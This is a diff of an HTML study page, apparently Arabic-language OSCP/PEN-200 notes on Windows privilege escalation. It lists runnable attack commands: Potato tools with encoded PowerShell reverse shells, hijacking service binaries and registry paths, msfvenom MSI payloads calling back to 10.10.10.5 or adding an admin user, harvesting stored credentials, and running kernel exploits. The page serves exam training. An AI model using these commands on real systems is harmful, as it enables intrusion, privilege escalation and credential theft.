+<tr><td><code>PrintSpoofer</code></td><td data-i18n="m17.cell68" data-i18n-html="1">build ≥ 14393 + spooler شغّال</td><td><code>-c</code></td></tr>
+<tr><td><code>GodPotato</code></td><td>build ≥ 9600 + .NET 4.8</td><td><code>-cmd</code></td></tr>
+<tr><td><code>JuicyPotato</code></td><td>build &lt; 17763</td><td><code>-p</code></td></tr>
+<tr><td><code>RoguePotato</code></td><td data-i18n="m17.cell69" data-i18n-html="1">build ≥ 17763 (يحتاج socat على 135)</td><td><code>-e</code></td></tr>
+<tr><td><code>SweetPotato</code></td><td data-i18n="m17.cell70" data-i18n-html="1">أي نسخة (تقنية تلقائية)</td><td><code>-p</code></td></tr>
+<tr><td><code>EfsPotato</code></td><td data-i18n="m17.cell71" data-i18n-html="1">build ≥ 17763 (عمليًا من 2016+)</td><td>positional</td></tr>
+<tr><td><code>HotPotato</code></td><td data-i18n="m17.cell72" data-i18n-html="1">قديم &lt; 2016</td><td><code>-cmd</code></td></tr>
+</tbody>
+</table></div>
+<h3 data-i18n="m17.el73" data-i18n-html="1">قرار Server 2019 / 2022 (build ≥ 17763)</h3>
+<ol>
+<li data-i18n="m17.li74" data-i18n-html="1"><strong>PrintSpoofer أولًا</strong> إذا كانت خدمة Print Spooler شغّالة — أنظف وأسرع.</li>
+<li data-i18n="m17.li75" data-i18n-html="1"><strong>GodPotato</strong> إذا الـspooler مقفّل (شائع على DC بعد PrintNightmare) وفيه .NET — الأكثر موثوقية من 2012R2 إلى 2022؛ ابدأ به إذا احتَرت.</li>
+<li data-i18n="m17.li76" data-i18n-html="1"><strong>RoguePotato</strong> احتياطي؛ يحتاج redirector بـsocat على بورت 135 من كالي.</li>
+</ol>
+<div class="box warn" data-i18n="m17.box77" data-i18n-html="1"><span class="tag">القرار ليس الـbuild وحده</span>
+        انظر أيضًا <strong>أي خدمة متاحة</strong> على الجهاز.</div>
+<p data-i18n="m17.el78" data-i18n-html="1">أمثلة أوامر (payload الـPowerShell يُحوَّل إلى UTF-16LE base64 لـ<code>-enc</code>):</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># PS reverse shell → UTF-16LE base64 لـ -enc (إلزامي)</span>
 <span class="tok-cmd">echo</span> <span class="tok-flag">-n</span> <span class="tok-str">"$PAYLOAD"</span> | <span class="tok-cmd">iconv</span> <span class="tok-flag">-f</span> ASCII <span class="tok-flag">-t</span> UTF-16LE | <span class="tok-cmd">base64</span> <span class="tok-flag">-w0</span>
 
 <span class="tok-cmd">PrintSpoofer64.exe</span> <span class="tok-flag">-c</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span>
@@ -355,184 +338,157 @@
 <span class="tok-cmt"># Kali: socat TCP-LISTEN:135,fork,reuseaddr TCP:&lt;victim&gt;:9999 &amp;</span>
 <span class="tok-cmd">SweetPotato.exe</span> <span class="tok-flag">-p</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span>
 <span class="tok-cmd">EfsPotato.exe</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span></code></pre></div>
-
-      <!-- 3 Services -->
-      <h2 id="m17-svc">3 · Service Misconfigurations · سوء إعداد الخدمات</h2>
-      <p>خدمات ويندوز غالبًا تعمل بصلاحية <strong>SYSTEM</strong>. إذا سيطرت على أي جزء من الخدمة (الملف، المسار، أو الإعدادات)، تنفّذ كودًا كـSYSTEM. هذا أهم قسم بعد Potato في الـOSCP.</p>
-
-      <h3>3.1 Insecure Service Permissions</h3>
-      <p>إذا ملكت صلاحية تعديل إعداد الخدمة، غيّر الـbinary الذي تشغّله:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># افحص صلاحياتك على الخدمة — تريد SERVICE_CHANGE_CONFIG أو SERVICE_ALL_ACCESS</span>
+<!-- 3 Services -->
+<h2 data-i18n="m17.el79" data-i18n-html="1" id="m17-svc">3 · Service Misconfigurations · سوء إعداد الخدمات</h2>
+<p data-i18n="m17.el80" data-i18n-html="1">خدمات ويندوز غالبًا تعمل بصلاحية <strong>SYSTEM</strong>. إذا سيطرت على أي جزء من الخدمة (الملف، المسار، أو الإعدادات)، تنفّذ كودًا كـSYSTEM. هذا أهم قسم بعد Potato في الـOSCP.</p>
+<h3>3.1 Insecure Service Permissions</h3>
+<p data-i18n="m17.el81" data-i18n-html="1">إذا ملكت صلاحية تعديل إعداد الخدمة، غيّر الـbinary الذي تشغّله:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># افحص صلاحياتك على الخدمة — تريد SERVICE_CHANGE_CONFIG أو SERVICE_ALL_ACCESS</span>
 <span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uwcqv</span> &lt;user&gt; &lt;ServiceName&gt;
 
 <span class="tok-cmd">sc</span> config &lt;ServiceName&gt; binPath= <span class="tok-str">"C:\Users\Public\rev.exe"</span>
 <span class="tok-cmd">sc</span> stop &lt;ServiceName&gt; &amp;&amp; <span class="tok-cmd">sc</span> start &lt;ServiceName&gt;</code></pre></div>
-
-      <h3>3.2 Unquoted Service Path</h3>
-      <p>إذا مسار الخدمة فيه مسافات وبدون علامات اقتباس، ويندوز يجرّب كل مقطع مقطوع + <code>.exe</code> بالترتيب:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># المسار: C:\Program Files\Vuln Service\bin\service.exe</span>
+<h3>3.2 Unquoted Service Path</h3>
+<p data-i18n="m17.el82" data-i18n-html="1">إذا مسار الخدمة فيه مسافات وبدون علامات اقتباس، ويندوز يجرّب كل مقطع مقطوع + <code>.exe</code> بالترتيب:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># المسار: C:\Program Files\Vuln Service\bin\service.exe</span>
 <span class="tok-cmt"># 1) C:\Program.exe</span>
 <span class="tok-cmt"># 2) C:\Program Files\Vuln.exe   ← ضع الملف هنا إذا لديك write</span>
 <span class="tok-cmt"># 3) C:\Program Files\Vuln Service\bin\service.exe  (الأصلي)</span></code></pre></div>
-      <div class="box danger">
-        <span class="tag">قاعدة التسمية</span>
-        اسم الملف الخبيث = <strong>المقطع المقطوع + .exe</strong> (ليس اسم الخدمة)، ويجب أن تملك <strong>write</strong> على المجلد الذي يقع فيه هذا المرشّح.
-      </div>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">wmic</span> service get name,pathname,startmode | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-str">"auto"</span> | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-flag">/v</span> <span class="tok-str">"c:\windows\\"</span> | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-flag">/v</span> <span class="tok-str">""""</span></code></pre></div>
-      <p>إعادة تشغيل الخدمة أفضل من إعادة الجهاز كاملًا:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">sc</span> stop &lt;svc&gt; &amp;&amp; <span class="tok-cmd">sc</span> start &lt;svc&gt;
+<div class="box danger" data-i18n="m17.box83" data-i18n-html="1"><span class="tag">قاعدة التسمية</span>
+        اسم الملف الخبيث = <strong>المقطع المقطوع + .exe</strong> (ليس اسم الخدمة)، ويجب أن تملك <strong>write</strong> على المجلد الذي يقع فيه هذا المرشّح.</div>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">wmic</span> service get name,pathname,startmode | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-str">"auto"</span> | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-flag">/v</span> <span class="tok-str">"c:\windows\\"</span> | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-flag">/v</span> <span class="tok-str">""""</span></code></pre></div>
+<p data-i18n="m17.el84" data-i18n-html="1">إعادة تشغيل الخدمة أفضل من إعادة الجهاز كاملًا:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">sc</span> stop &lt;svc&gt; &amp;&amp; <span class="tok-cmd">sc</span> start &lt;svc&gt;
 <span class="tok-cmt"># احتياطي إذا لم تستطع إعادة الخدمة (يحتاج SeShutdownPrivilege):</span>
 <span class="tok-cmd">shutdown</span> <span class="tok-flag">/r</span> <span class="tok-flag">/t</span> 0</code></pre></div>
-
-      <h3>3.3 Weak Binary Permissions</h3>
-      <p>إعداد الخدمة سليم، لكنك تستطيع الكتابة فوق ملف الـexe نفسه ← استبدله بحمولة خبيثة.</p>
-
-      <h3>3.4 Weak Registry Permissions</h3>
-      <p>إذا ملكت write على مفتاح الخدمة في الريجستري، عدّل <code>ImagePath</code> مباشرة:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uvwqk</span> HKLM\System\CurrentControlSet\Services\&lt;svc&gt;
+<h3>3.3 Weak Binary Permissions</h3>
+<p data-i18n="m17.el85" data-i18n-html="1">إعداد الخدمة سليم، لكنك تستطيع الكتابة فوق ملف الـexe نفسه ← استبدله بحمولة خبيثة.</p>
+<h3>3.4 Weak Registry Permissions</h3>
+<p data-i18n="m17.el86" data-i18n-html="1">إذا ملكت write على مفتاح الخدمة في الريجستري، عدّل <code>ImagePath</code> مباشرة:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uvwqk</span> HKLM\System\CurrentControlSet\Services\&lt;svc&gt;
 <span class="tok-cmd">reg</span> add <span class="tok-str">"HKLM\System\CurrentControlSet\Services\&lt;svc&gt;"</span> <span class="tok-flag">/v</span> ImagePath <span class="tok-flag">/t</span> REG_EXPAND_SZ <span class="tok-flag">/d</span> <span class="tok-str">"C:\Users\Public\rev.exe"</span> <span class="tok-flag">/f</span></code></pre></div>
-
-      <h3>3.5 DLL Hijacking</h3>
-      <p>إذا الخدمة تبحث عن DLL ولا تجده، أو تستطيع الكتابة في مجلد يأتي أولًا في ترتيب البحث ← ضع DLL خبيثًا بنفس الاسم. استخدم Procmon وابحث عن <code>NAME NOT FOUND</code>.</p>
-
-      <h3>3.6 أدوات الكشف ونصيحة الثبات</h3>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uwcqv</span> *          <span class="tok-cmt"># كل الخدمات التي تستطيع تعديلها</span>
+<h3>3.5 DLL Hijacking</h3>
+<p data-i18n="m17.el87" data-i18n-html="1">إذا الخدمة تبحث عن DLL ولا تجده، أو تستطيع الكتابة في مجلد يأتي أولًا في ترتيب البحث ← ضع DLL خبيثًا بنفس الاسم. استخدم Procmon وابحث عن <code>NAME NOT FOUND</code>.</p>
+<h3 data-i18n="m17.el88" data-i18n-html="1">3.6 أدوات الكشف ونصيحة الثبات</h3>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uwcqv</span> *          <span class="tok-cmt"># كل الخدمات التي تستطيع تعديلها</span>
 <span class="tok-cmd">powershell</span> <span class="tok-flag">-ep</span> bypass
 . .\PowerUp.ps1 ; <span class="tok-cmd">Invoke-AllChecks</span>
 <span class="tok-cmd">winPEAS.exe</span> ; <span class="tok-cmd">SharpUp.exe</span></code></pre></div>
-      <div class="box tip">
-        <span class="tag">ثبات الامتحان</span>
-        بعد حصولك على SYSTEM، أعد الخدمة إلى حالتها الأصلية إن استطعت، حتى لا تخرب الجهاز وتخسر نقاطًا.
-      </div>
-
-      <!-- 4 AlwaysInstallElevated -->
-      <h2 id="m17-aie">4 · AlwaysInstallElevated</h2>
-      <p>سوء إعداد في Group Policy يسمح لأي مستخدم بتثبيت حزمة <code>.msi</code> بصلاحية <strong>SYSTEM</strong>. الشرط الحاسم: المفتاحان معًا = <code>0x1</code> (HKCU <strong>و</strong> HKLM). إذا نقص أحدهما أو كان صفرًا، الاستغلال لا يعمل.</p>
-      <ul>
-        <li><strong>HKLM</strong> = Local Machine، إعداد على مستوى الجهاز كامل (كل المستخدمين).</li>
-        <li><strong>HKCU</strong> = Current User، إعداد للمستخدم الحالي فقط.</li>
-      </ul>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">reg</span> query HKCU\Software\Policies\Microsoft\Windows\Installer <span class="tok-flag">/v</span> AlwaysInstallElevated
+<div class="box tip" data-i18n="m17.box89" data-i18n-html="1"><span class="tag">ثبات الامتحان</span>
+        بعد حصولك على SYSTEM، أعد الخدمة إلى حالتها الأصلية إن استطعت، حتى لا تخرب الجهاز وتخسر نقاطًا.</div>
+<!-- 4 AlwaysInstallElevated -->
+<h2 data-i18n="m17.el90" data-i18n-html="1" id="m17-aie">4 · AlwaysInstallElevated</h2>
+<p data-i18n="m17.el91" data-i18n-html="1">سوء إعداد في Group Policy يسمح لأي مستخدم بتثبيت حزمة <code>.msi</code> بصلاحية <strong>SYSTEM</strong>. الشرط الحاسم: المفتاحان معًا = <code>0x1</code> (HKCU <strong>و</strong> HKLM). إذا نقص أحدهما أو كان صفرًا، الاستغلال لا يعمل.</p>
+<ul>
+<li data-i18n="m17.li92" data-i18n-html="1"><strong>HKLM</strong> = Local Machine، إعداد على مستوى الجهاز كامل (كل المستخدمين).</li>
+<li data-i18n="m17.li93" data-i18n-html="1"><strong>HKCU</strong> = Current User، إعداد للمستخدم الحالي فقط.</li>
+</ul>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">reg</span> query HKCU\Software\Policies\Microsoft\Windows\Installer <span class="tok-flag">/v</span> AlwaysInstallElevated
 <span class="tok-cmd">reg</span> query HKLM\Software\Policies\Microsoft\Windows\Installer <span class="tok-flag">/v</span> AlwaysInstallElevated</code></pre></div>
-      <p>الاستغلال:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># على كالي: اصنع msi يشغّل reverse shell</span>
+<p data-i18n="m17.el94" data-i18n-html="1">الاستغلال:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># على كالي: اصنع msi يشغّل reverse shell</span>
 <span class="tok-cmd">msfvenom</span> <span class="tok-flag">-p</span> windows/x64/shell_reverse_tcp LHOST=10.10.10.5 LPORT=443 <span class="tok-flag">-f</span> msi <span class="tok-flag">-o</span> evil.msi
 
 <span class="tok-cmt"># على الهدف بعد رفع الملف</span>
 <span class="tok-cmd">msiexec</span> <span class="tok-flag">/quiet</span> <span class="tok-flag">/qn</span> <span class="tok-flag">/i</span> C:\Users\Public\evil.msi</code></pre></div>
-      <p><code>/quiet /qn</code> = بدون واجهة، و<code>/i</code> = install. الـMSI ينفّذ كـSYSTEM.</p>
-      <h3>بدائل جانبية مفيدة</h3>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># أضف أدمن محلي — أثبت أحيانًا إذا الشِل يموت</span>
+<p data-i18n="m17.el95" data-i18n-html="1"><code>/quiet /qn</code> = بدون واجهة، و<code>/i</code> = install. الـMSI ينفّذ كـSYSTEM.</p>
+<h3 data-i18n="m17.el96" data-i18n-html="1">بدائل جانبية مفيدة</h3>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># أضف أدمن محلي — أثبت أحيانًا إذا الشِل يموت</span>
 <span class="tok-cmd">msfvenom</span> <span class="tok-flag">-p</span> windows/adduser USER=hacker PASS=Pass123! <span class="tok-flag">-f</span> msi <span class="tok-flag">-o</span> add.msi
 
 <span class="tok-cmt"># PowerUp يصنع MSI تلقائيًا (مفيد إذا AV يحذف msfvenom)</span>
 <span class="tok-cmd">Write-UserAddMSI</span>    <span class="tok-cmt"># يُخرج UserAdd.msi — شغّله بـ msiexec</span></code></pre></div>
-      <div class="box tip">
-        <span class="tag">الكشف</span>
-        PowerUp يكشفه تلقائيًا عبر <code>Invoke-AllChecks</code> تحت <code>[*] Checking for AlwaysInstallElevated</code>.
-      </div>
-
-      <!-- 5 Stored Creds -->
-      <h2 id="m17-creds">5 · Stored Credentials &amp; Autologon</h2>
-      <p>قسم مربح: كثيرًا ما يعطيك باسووردًا جاهزًا بلا أي exploit.</p>
-
-      <h3>5.1 cmdkey / Credential Manager</h3>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">cmdkey</span> <span class="tok-flag">/list</span>        <span class="tok-cmt"># بيانات محفوظة؟</span>
+<div class="box tip" data-i18n="m17.box97" data-i18n-html="1"><span class="tag">الكشف</span>
+        PowerUp يكشفه تلقائيًا عبر <code>Invoke-AllChecks</code> تحت <code>[*] Checking for AlwaysInstallElevated</code>.</div>
+<!-- 5 Stored Creds -->
+<h2 data-i18n="m17.el98" data-i18n-html="1" id="m17-creds">5 · Stored Credentials &amp; Autologon</h2>
+<p data-i18n="m17.el99" data-i18n-html="1">قسم مربح: كثيرًا ما يعطيك باسووردًا جاهزًا بلا أي exploit.</p>
+<h3 data-i18n="m17.h3_cmdkey">5.1 cmdkey / Credential Manager</h3>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">cmdkey</span> <span class="tok-flag">/list</span>        <span class="tok-cmt"># بيانات محفوظة؟</span>
 <span class="tok-cmt"># استخدمها بلا معرفة الباسورد:</span>
 <span class="tok-cmd">runas</span> <span class="tok-flag">/savecred</span> <span class="tok-flag">/user:</span>ADMIN <span class="tok-str">"C:\Users\Public\rev.exe"</span></code></pre></div>
-      <div class="box tip">
-        <span class="tag">نقطة يغفلها كثيرون</span>
-        <code>/savecred</code> يجعل <code>runas</code> يستخدم الـcredential المحفوظ في Credential Manager دون أن يسألك الباسورد — فتنفّذ بصلاحية Administrator وأنت لا تعرف كلمة المرور.
-      </div>
-
-      <h3>5.2 Autologon في الريجستري</h3>
-      <p><code>DefaultPassword</code> يظهر أحيانًا كنص واضح (plaintext):</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">reg</span> query <span class="tok-str">"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"</span> <span class="tok-flag">/v</span> DefaultPassword
+<div class="box tip" data-i18n="m17.box100" data-i18n-html="1"><span class="tag">نقطة يغفلها كثيرون</span>
+<code>/savecred</code> يجعل <code>runas</code> يستخدم الـcredential المحفوظ في Credential Manager دون أن يسألك الباسورد — فتنفّذ بصلاحية Administrator وأنت لا تعرف كلمة المرور.</div>
+<h3 data-i18n="m17.el101" data-i18n-html="1">5.2 Autologon في الريجستري</h3>
+<p data-i18n="m17.el102" data-i18n-html="1"><code>DefaultPassword</code> يظهر أحيانًا كنص واضح (plaintext):</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">reg</span> query <span class="tok-str">"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"</span> <span class="tok-flag">/v</span> DefaultPassword
 <span class="tok-cmd">reg</span> query <span class="tok-str">"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"</span> <span class="tok-flag">/v</span> DefaultUserName</code></pre></div>
-
-      <h3>5.3 Unattend / Sysprep</h3>
-      <p>باسورد التثبيت قد يكون base64 داخل الملفات:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code>C:\Windows\Panther\Unattend.xml
+<h3 data-i18n="m17.h3_unattend">5.3 Unattend / Sysprep</h3>
+<p data-i18n="m17.el103" data-i18n-html="1">باسورد التثبيت قد يكون base64 داخل الملفات:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code>C:\Windows\Panther\Unattend.xml
 C:\Windows\Panther\Autounattend.xml
 C:\Windows\System32\sysprep\sysprep.inf
 <span class="tok-cmt"># الباسورد داخل &lt;Password&gt;&lt;Value&gt;...&lt;/Value&gt; — فك base64</span></code></pre></div>
-
-      <h3>5.4 PowerShell History</h3>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">type</span> %APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code></pre></div>
-
-      <h3>5.5 بحث عام وبيانات التطبيقات</h3>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">findstr</span> <span class="tok-flag">/si</span> password *.txt *.ini *.config *.xml
+<h3 data-i18n="m17.h3_pshist">5.4 PowerShell History</h3>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">type</span> %APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code></pre></div>
+<h3 data-i18n="m17.el104" data-i18n-html="1">5.5 بحث عام وبيانات التطبيقات</h3>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">findstr</span> <span class="tok-flag">/si</span> password *.txt *.ini *.config *.xml
 <span class="tok-cmd">netsh</span> wlan show profile          <span class="tok-cmt"># بروفايلات WiFi + مفاتيحها</span></code></pre></div>
-      <p>ابحث أيضًا في المتصفحات وPuTTY وغيرها. <strong>winPEAS</strong> يخرج معظم هذا تلقائيًا.</p>
-
-      <!-- 6 Kernel -->
-      <h2 id="m17-kernel">6 · Kernel Exploits · حل أخير</h2>
-      <div class="box danger">
-        <span class="tag">آخر حل دائمًا</span>
-        استغلال الكيرنل قد يسبب <strong>BSOD / كراش</strong> للجهاز وتخسر نقاط الامتحان. جرّبه فقط بعد استنفاد الخدمات والبيانات وAlwaysInstallElevated.
-      </div>
-      <ol>
-        <li><strong>اجمع معلومات النظام والتحديثات:</strong>
-          <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">systeminfo</span>      <span class="tok-cmt"># اسم النسخة، الـbuild، و Hotfix(s)</span></code></pre></div>
-        </li>
-        <li><strong>طابقها مع exploit معروف:</strong>
-          <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># Windows Exploit Suggester - Next Generation</span>
+<p data-i18n="m17.el105" data-i18n-html="1">ابحث أيضًا في المتصفحات وPuTTY وغيرها. <strong>winPEAS</strong> يخرج معظم هذا تلقائيًا.</p>
+<!-- 6 Kernel -->
+<h2 data-i18n="m17.el106" data-i18n-html="1" id="m17-kernel">6 · Kernel Exploits · حل أخير</h2>
+<div class="box danger" data-i18n="m17.box107" data-i18n-html="1"><span class="tag">آخر حل دائمًا</span>
+        استغلال الكيرنل قد يسبب <strong>BSOD / كراش</strong> للجهاز وتخسر نقاط الامتحان. جرّبه فقط بعد استنفاد الخدمات والبيانات وAlwaysInstallElevated.</div>
+<ol>
+<li><span data-i18n="m17.li_intro_k1" data-i18n-html="1"><strong>اجمع معلومات النظام والتحديثات:</strong></span><div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">systeminfo</span>      <span class="tok-cmt"># اسم النسخة، الـbuild، و Hotfix(s)</span></code></pre></div>
+</li>
+<li><span data-i18n="m17.li_intro_k2" data-i18n-html="1"><strong>طابقها مع exploit معروف:</strong></span><div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># Windows Exploit Suggester - Next Generation</span>
 <span class="tok-cmd">wesng</span>          <span class="tok-cmt"># يحلل مخرجات systeminfo ويخرج CVEs قابلة للاستغلال</span>
 <span class="tok-cmt"># أو Watson / windows-exploit-suggester.py</span></code></pre></div>
-        </li>
-        <li><strong>أمثلة مشهورة في الـOSCP:</strong>
-          <ul>
-            <li><strong>MS16-032</strong> (Secondary Logon)</li>
-            <li><strong>MS15-051</strong> (ClientCopyImage)</li>
-            <li><strong>MS10-015 / MS11-046</strong> للأنظمة القديمة</li>
-            <li><strong>PrintNightmare (CVE-2021-1675)</strong> للأحدث</li>
-          </ul>
-        </li>
-        <li><strong>نفّذ:</strong>
-          <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># ارفع الـexploit المصرَّف وشغّله</span>
+</li>
+<li><span data-i18n="m17.li_intro_k3" data-i18n-html="1"><strong>أمثلة مشهورة في الـOSCP:</strong></span><ul>
+<li><strong>MS16-032</strong> (Secondary Logon)</li>
+<li><strong>MS15-051</strong> (ClientCopyImage)</li>
+<li data-i18n="m17.li108" data-i18n-html="1"><strong>MS10-015 / MS11-046</strong> للأنظمة القديمة</li>
+<li data-i18n="m17.li109" data-i18n-html="1"><strong>PrintNightmare (CVE-2021-1675)</strong> للأحدث</li>
+</ul>
+</li>
+<li><span data-i18n="m17.li_intro_k4" data-i18n-html="1"><strong>نفّذ:</strong></span><div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># ارفع الـexploit المصرَّف وشغّله</span>
 C:\Users\Public\exploit.exe</code></pre></div>
-        </li>
-      </ol>
-      <div class="box warn">
-        <span class="tag">نصائح أمان</span>
-        طابق معمارية الـexploit (x86/x64)، وفضّل binary جاهزًا مصرَّفًا بدل التصريف على الهدف، ولا تشغّله إلا إذا فشلت الطرق النظيفة.
-      </div>
-
-      <h2 id="m17-exam">7 · خلاصة المسار</h2>
-      <div class="box tip">
-        <span class="tag">ترتيب عملي للامتحان</span>
-        تعداد → SeImpersonate/Potato → سوء إعداد الخدمات → AlwaysInstallElevated → بيانات محفوظة → Kernel (أخيرًا).
-      </div>
-      <div class="tablewrap"><table>
-        <thead><tr><th>عندك</th><th>الإجراء</th></tr></thead>
-        <tbody>
-          <tr><td><code>SeImpersonate</code> Enabled</td><td>PrintSpoofer / GodPotato حسب الـbuild والخدمة</td></tr>
-          <tr><td>خدمة قابلة للتعديل / unquoted</td><td><code>sc config</code> أو إسقاط exe بالمقطع المقطوع</td></tr>
-          <tr><td>AlwaysInstallElevated = 0x1 في المفتاحين</td><td><code>msfvenom -f msi</code> + <code>msiexec</code> (أو Write-UserAddMSI)</td></tr>
-          <tr><td><code>cmdkey /list</code> يعرض Admin</td><td><code>runas /savecred</code></td></tr>
-          <tr><td>لا شيء مما سبق</td><td><code>systeminfo</code> → wesng → kernel exploit بحذر</td></tr>
-        </tbody>
-      </table></div>
-
-      <footer>
-        <p>playbook نوري: <a href="https://nufe.app" target="_blank" rel="noopener">nufe.app</a></p>
-        <p style="color:var(--dim)">PEN-200 / OSCP study notes · الموديولان 16 و 17 متاحان · باقي الموديولات قريبًا.</p>
-      </footer>
-    </section>
-
-    <!-- placeholder container -->
-    <section class="section" id="placeholder">
-      <div class="placeholder">
-        <div class="big">{ · · · }</div>
-        <h2 id="ph-title">قريبًا</h2>
-        <p>لم نضف هذا الموديول بعد. المتاح حاليًا: الموديولان 16 و 17.</p>
-      </div>
-    </section>
-
-  </main>
+</li>
+</ol>
+<div class="box warn" data-i18n="m17.box110" data-i18n-html="1"><span class="tag">نصائح أمان</span>
+        طابق معمارية الـexploit (x86/x64)، وفضّل binary جاهزًا مصرَّفًا بدل التصريف على الهدف، ولا تشغّله إلا إذا فشلت الطرق النظيفة.</div>
+<h2 data-i18n="m17.el111" data-i18n-html="1" id="m17-exam">7 · خلاصة المسار</h2>
+<div class="box tip" data-i18n="m17.box112" data-i18n-html="1"><span class="tag">ترتيب عملي للامتحان</span>
+        تعداد → SeImpersonate/Potato → سوء إعداد الخدمات → AlwaysInstallElevated → بيانات محفوظة → Kernel (أخيرًا).</div>
+<div class="tablewrap"><table>
+<thead><tr><th data-i18n="m17.cell113" data-i18n-html="1">عندك</th><th data-i18n="m17.cell114" data-i18n-html="1">الإجراء</th></tr></thead>
+<tbody>
+<tr><td><code>SeImpersonate</code> Enabled</td><td data-i18n="m17.cell115" data-i18n-html="1">PrintSpoofer / GodPotato حسب الـbuild والخدمة</td></tr>
+<tr><td data-i18n="m17.cell116" data-i18n-html="1">خدمة قابلة للتعديل / unquoted</td><td data-i18n="m17.cell117" data-i18n-html="1"><code>sc config</code> أو إسقاط exe بالمقطع المقطوع</td></tr>
+<tr><td data-i18n="m17.cell118" data-i18n-html="1">AlwaysInstallElevated = 0x1 في المفتاحين</td><td data-i18n="m17.cell119" data-i18n-html="1"><code>msfvenom -f msi</code> + <code>msiexec</code> (أو Write-UserAddMSI)</td></tr>
+<tr><td data-i18n="m17.cell120" data-i18n-html="1"><code>cmdkey /list</code> يعرض Admin</td><td><code>runas /savecred</code></td></tr>
+<tr><td data-i18n="m17.cell121" data-i18n-html="1">لا شيء مما سبق</td><td data-i18n="m17.cell122" data-i18n-html="1"><code>systeminfo</code> → wesng → kernel exploit بحذر</td></tr>
+</tbody>
+</table></div>
+<footer>
+<p data-i18n="ui.footer_playbook" data-i18n-html="1">playbook نوري: <a href="https://nufe.app" rel="noopener" target="_blank">nufe.app</a></p>
+<p data-i18n="ui.footer_note" data-i18n-html="1" style="color:var(--dim)">PEN-200 / OSCP study notes · الموديولان 16 و 17 متاحان · باقي الموديولات قريبًا.</p>
+</footer>
+</section>
+<!-- placeholder container -->
+<section class="section" id="placeholder">
+<div class="placeholder">
+<div class="big">{ · · · }</div>
+<h2 data-i18n="ui.soon_title" id="ph-title">قريبًا</h2>
+<p data-i18n="ui.soon_body">لم نضف هذا الموديول بعد. المتاح حاليًا: الموديولان 16 و 17.</p>
 </div>
-
+</section>
+</main>
+</div>
 <script>
